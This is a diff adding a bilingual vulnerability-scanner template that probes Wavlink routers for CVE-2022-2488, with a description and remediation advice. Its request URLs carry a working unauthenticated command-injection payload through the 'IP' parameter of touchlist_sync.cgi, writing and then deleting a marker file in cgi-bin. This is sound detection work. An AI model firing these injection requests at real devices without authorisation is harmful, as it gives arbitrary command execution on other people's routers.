@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-wavlink-touchlist-rce
+CVEId: "CVE-2022-2488"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/cgi-bin/touchlist_sync.cgi?IP=;echo+ts7f3a9c2e8b1d4p6>./1ts4.txt;"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "IP 参数拼入命令，将固定标记写入 cgi-bin 目录"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/cgi-bin/1ts4.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取写入文件验证命令执行"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/cgi-bin/touchlist_sync.cgi?IP=;rm+-f+./1ts4.txt;"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "清理探测残留文件"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "ts7f3a9c2e8b1d4p6"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: []
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Wavlink touchlist_sync.cgi 远程命令执行（探测版）"
+    Description: |
+      Wavlink 路由器 /cgi-bin/touchlist_sync.cgi 的 IP 参数未过滤即拼入系统命令（CVE-2022-2488），未授权即可执行任意命令。
+      判定依据（两步取回验证）：第 1 步借命令注入把固定标记 ts7f3a9c2e8b1d4p6 写入 /cgi-bin/1ts4.txt，第 2 步 GET 回取验证；第 3 步删除探测文件，不在目标留下痕迹。
+    Solution: |
+      升级固件；对 IP 参数做 IP 格式校验；禁用 cgi-bin 目录的文件创建。
+  en:
+    Name: "Wavlink touchlist_sync.cgi RCE (Probe)"
+    Description: |
+      The IP parameter of /cgi-bin/touchlist_sync.cgi on Wavlink routers is concatenated into shell commands unsanitized (CVE-2022-2488), allowing unauthenticated command execution.
+      Detection (two-step fetch-back): step 1 writes the fixed marker ts7f3a9c2e8b1d4p6 to /cgi-bin/1ts4.txt via injection, step 2 GETs it back; step 3 removes the probe file, leaving no trace.
+    Solution: |
+      Upgrade firmware; validate the IP parameter; forbid file creation under cgi-bin.
